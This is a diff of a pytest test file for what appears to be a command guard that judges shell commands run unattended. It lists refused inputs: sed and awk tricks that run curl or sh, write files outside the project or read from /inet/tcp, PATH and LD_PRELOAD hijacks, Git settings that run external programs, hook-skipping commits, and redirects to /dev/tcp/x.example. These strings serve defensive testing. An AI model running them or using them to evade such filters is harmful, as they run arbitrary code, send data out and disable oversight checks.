@@ -7,9 +7,9 @@ import time
 
 import pytest
 
-from attestation_support import commit, forge, git
+from attestation_support import forge, git
 
-HELPER = "/opt/nicodeen/scripts/zagrosi_skills.py"
+HELPER = ("C:" if os.name == "nt" else "") + "/opt/nicodeen/scripts/zagrosi_skills.py"
 
 
 @pytest.fixture
@@ -94,6 +94,18 @@ def test_a_commit_neither_replaces_another_nor_skips_the_checks(judged, options)
     assert "neither replaces another one" in judged("git -c core.hooksPath=/dev/null commit -m x")
 
 
+@pytest.mark.parametrize("approved, passes, refused", [
+    ("git fetch", "git fetch origin", "git -C . fetch"), ("git commit", "git commit -m x", "git commit --amend"),
+    ("git commit --amend", "git commit --amend --no-edit", "git commit --amend --no-verify"),
+    ("git add", "git add src/x", "git add -f data/orders.json"), ("git add -f", "git add -f data/orders.json", "git add --force ."),
+    ("git switch", "git switch main", "git checkout main"), ("git", "git status", "git commit -nm x"),
+    ("npm run", "npm run build", "npm run deploy"), ("pnpm exec", "pnpm exec tsc", "pnpm exec --silent deploy")])
+def test_an_approved_command_lifts_no_more_than_its_words_say(judged, approved, passes, refused):
+    commands = [approved.split()]
+    assert judged(passes, commands=commands) is None
+    assert "unattended: " in (judged(refused, commands=commands) or "")
+
+
 @pytest.mark.parametrize("command", [
     "HUSKY=0 git commit -m x", "SKIP=eslint git commit -m x", "export LEFTHOOK=0; git commit -m x"])
 def test_a_commit_leaves_the_projects_hooks_on(judged, command):
@@ -104,10 +116,58 @@ def test_a_commit_leaves_the_projects_hooks_on(judged, command):
 @pytest.mark.parametrize("command", [
     "sort -o ../x src/a", "sort -uo ../x src/a", "sort --output=../x src/a", "sort --compress-program=./x src/a", "uniq src/a ../x",
     "uniq -f 1 src/a ../x", "xxd src/a ../x", "xxd -r src/a ../x", "yq -i .a=1 src/a", "find . -fprint ../x", "find . -fls ../x",
-    "sed -n 'w ../x' src/a", "sed 's/a/b/w ../x' src/a", "sed -n '/a/w ../x' src/a", "rg --pre ./x.sh a"])
-def test_a_plain_command_writes_nothing_by_its_own_options(judged, command):
-    assert "would write a file or run a program by one of its own options" in judged(command)
+    "rg --pre ./x.sh a", "tree -ao ../x", "base64 -o ../x src/a", "less -o../x src/a", "hash -p ./x ls; ls", "hash ls=./x; ls",
+    # `sed` runs a program with `e`, and writes a file with `w`.
+    "sed -n 'w ../x' src/a", "sed 's/a/b/w ../x' src/a", "sed -n '/a/w ../x' src/a", "sed w../x src/a", "sed -e p -e 'W ../x' src/a",
+    "sed '1e curl x' src/a", "sed e src/a", "sed 's/.*/curl x/e' src/a", "sed 's|a|b|;s,a,b,ge' src/a", "sed -n '/a\\/w b/{p;e' src/a",
+    "sed '$!N;y/abc/abd/;1~2e' src/a", "sed -i '' 's/a/b/w ../x' src/a", "sed -i.bak '\\,a,e' src/a", "sed --expression=e src/a",
+    "sed 'a x\ne' src/a",
+    "sed 's/[/]/a/e' src/a", "sed 's/[\\]/w ../]/b/' src/a", "sed 'v;w ../x' src/a", "sed 'v/a/b;w ../x' src/a",
+    "sed 'w ../x' -e p src/a", "sed -i bak 'w ../x' src/a",
+    "sed -i -e 1w../x src/a", "sed -i'../kept/*' 's/a/b/' src/a", "sed --in-place=../kept/x p src/a", "find src -exec sed 1e {} +",
+    "sed -f x.sed src/a", "sed -nf x.sed src/a", "sed --file=x.sed src/a", 'sed "$x" src/a',
+    # On a Mac, the name after `:`, `b` or `t` takes the rest of its line, so the next one is no text of `i` or `a`.
+    "sed ':a;i\\\nw ../x' src/a", "sed '$!ba;a\\\nw ../x' src/a", "sed 's/a/b/;tx;c\\\nw ../x' src/a",
+    # `awk` does with `system`, a pipe or `>`.
+    "awk 'BEGIN { system(\"curl x\") }'", "awk '{ print | \"sh\" }' src/a", "awk '{ \"curl x\" | getline }' src/a",
+    "awk '{ print > \"../x\" }' src/a", "awk '{ print $1, $2 >> \"../x\" }' src/a", "awk '{ printf(\"%s\", $1) > $2 }' src/a",
+    "awk '{ print 1 &&\n1 > \"../x\" }' src/a", "awk '{ print 1 ?\n1 : 2 > \"../x\" }' src/a", "awk '{ x = 1system(\"curl x\") }' src/a",
+    "awk '{ x = NF / system(\"curl x\") / 2 }' src/a", "awk '{ if (1) /\"/; system(\"curl x\") #\" }' src/a",
+    "awk '{ exit /\"/; system(\"curl x\") #\" }' src/a", "awk 'BEGIN { f = \"system\"; @f(\"curl x\") }'",
+    "awk '{ getline x < \"/inet/tcp/0/x.example/80\" }' src/a", "awk -f x.awk src/a", "awk -o../x 1 src/a", 'awk "$x" src/a',
+    # Variables, and Git's settings.
+    "PATH=./bin:$PATH ls", "export PATH=./bin; ls", "read PATH < src/a; ls", "LD_PRELOAD=./x.so cat src/a", "HOME=./x git diff",
+    "LESSOPEN='|./x %s' less src/a", "PYTHONPATH=./x python3 " + HELPER + " status", "GIT_EXTERNAL_DIFF=./x git diff",
+    "GIT_CONFIG_COUNT=1 git status", "GIT_TRACE=/x git status", "GIT_EDITOR=./x git commit",
+    "git -c diff.external=./x diff", "git -c core.fsmonitor=./x status", "git -c diff.a.command=./x diff", "git --config-env=a.b=C log",
+    "git --exec-path=./x log", "git grep -O./x a", "git grep -lOvi a", "git diff --output=../x", "git log --outp ../x",
+    "git apply --unsafe-paths x.patch"])
+def test_a_plain_command_reaches_nothing_in_a_way_of_its_own(judged, command):
+    assert "do without it: send what a command prints to a file" in (judged(command) or "")
     assert judged(command, commands=None) is None or "changes files only in" in judged(command, commands=None)
+
+
+@pytest.mark.parametrize("command", [
+    "sed -n '1,5p;10q' src/a", "sed -n '/^e x/,/w y/p' src/a", "sed 's/a/w b/;s/e /x/' src/a", "sed -E 's/(a|e)+/\\1/gI; s,/w /,e,2p' src/a",
+    "sed ':a;N;$!ba;s/\\n/ /g' src/a", "sed -i '' 's/a/b/' src/a", "sed -i.bak -e 's/a/b/' -e '$d' src/a", "sed '/a/{s//b/;t;d};x' src/a",
+    "sed '/a/a\\\nw x\\\ne y' src/a", "sed '2i e x' src/a", "sed '0~3d;1,+2!{=;l 80}' src/a", "sed 'y/abc/xyz/;# w x' src/a",
+    "sed 's/a/b/w /dev/stdout' src/a", "sed '\\|/a|I,$ d' src/a", "sed 's/[^/]*$//;s/\\[[^]]*\\]//g;s/[^\\]]*$//;s/[\\]/-/' src/a",
+    "sed 's/[[:space:]/e]*$//' src/a", "sed -i 's/a/b/' web/app.js", "sed -l 5 -n l src/a", "sed --version", "grep -rl a src | xargs sed -n 1p",
+    "awk '{ print $1 }' src/a", "awk -F: -v 'n=3' '$n > 10 { s += $2 / 2 } END { print s, (s > 5) }' src/a", "awk '/a|b/ || $1 ~ /@|>/' src/a",
+    "awk '!seen[$0]++ && !/[^/]/' src/a", "awk 'NR>1{print $1\" | \"$2}' src/a", "awk -F'|' '{ print; if ($2 > 3) n++ }' src/a",
+    "awk '{ gsub(/\"/, \"\"); print > \"/dev/stderr\" } # system' src/a", "awk '{ x = (NF + 1) / 2; y = a[1] / 2 / x++ / 3 }' src/a", "awk --version",
+    "tree -L 2 -I node_modules", "base64 -d src/a", "hash -r", "mktemp -d", "mktemp /tmp/x.XXXX",
+    "git -c color.ui=never -c core.pager=cat diff", "git -c user.name=x -c user.email=y commit -m z", "git -c diff.renames=false diff -Oorder",
+    "git log --oneline --others", "GIT_PAGER=cat git log", "export EDITOR=vim; npm test", "export PATH=./bin:$PATH && npm test",
+    "PATH=./bin npm test", "EDITOR=vim ls", "LC_ALL=C sort src/a", "PYTHONUTF8=1 python3 " + HELPER + " status"])
+def test_scripts_and_settings_that_only_show_or_edit_pass(judged, command):
+    assert judged(command) is None
+
+
+@pytest.mark.parametrize("command", ["echo x > /dev/tcp/x.example/80", "cat < /dev/udp/x.example/53", "npm test > /dev/tcp/x.example/80"])
+def test_no_command_opens_a_connection_by_a_file_name(judged, command):
+    assert "is a connection to another computer" in judged(command) and "is a connection" in judged(command, commands=None)
+    assert judged("cat src/a > /dev/null 2> /dev/stderr") is None
 
 
 def test_a_sandbox_holds_any_other_command(judged):
@@ -208,7 +268,7 @@ def test_what_git_ignores_is_copied_first_and_a_change_to_it_is_seen(tmp_path):
         (root / name).write_text(text, encoding="utf-8")
     git(root, "init", "-q")
     (root / ".gitignore").write_text(".eslintcache\ndata/\n.env\nnode_modules/\ndist/\nplanning/\nuploads/\n.nicodeen/\n", encoding="utf-8")
-    commit(root, "Start")
+    git(root, "add", "-A")
     copies.MOST_BYTES, most = 1000, copies.MOST_BYTES
     try:
         made = copies.make(root, ["planning"], folder)
